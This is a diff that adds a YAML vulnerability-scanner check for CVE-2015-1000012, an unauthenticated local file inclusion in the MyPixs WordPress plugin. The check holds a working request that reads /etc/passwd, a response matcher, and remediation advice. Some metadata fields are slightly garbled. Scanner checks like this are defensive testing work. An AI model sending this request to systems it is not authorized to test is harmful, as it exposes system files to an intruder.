@@ -1,0 +1,70 @@
+Id:
+VulnIde: 'vuln-Tss-17395'
+Name: 'MyPixs <= 0.3 - Unauthenticated Local File Inclusion (LFI)'
+CVEId: 'CVE-2015-1000012'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/wp-content/plugins/mypixs/mypixs/downloadpage.php?url=/etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: 'nuclei 语料路径请求（已归一化）'
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: |-
+      root:.*:0:0:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      200
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】MyPixs <= 0.3 - Unauthenticated Local File Inclusion (LFI)
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-30226），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：c,v,e,,,c,v,e,2
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-30226）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=130226
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: MyPixs <= 0.3 - Unauthenticated Local File Inclusion (LFI)
+    Description: |
+      【语料描述】MyPixs <= 0.3 - Unauthenticated Local File Inclusion (LFI)
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-30226），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：c,v,e,,,c,v,e,2
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-30226）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: MyPixs <= 0.3 - Unauthenticated Local File Inclusion (LFI)
+    Description: |
+      [Corpus] MyPixs <= 0.3 - Unauthenticated Local File Inclusion (LFI) (xsssql aid-30226). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 2 matcher rule(s). Tags: c,v,e,,,c,v,e,2.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
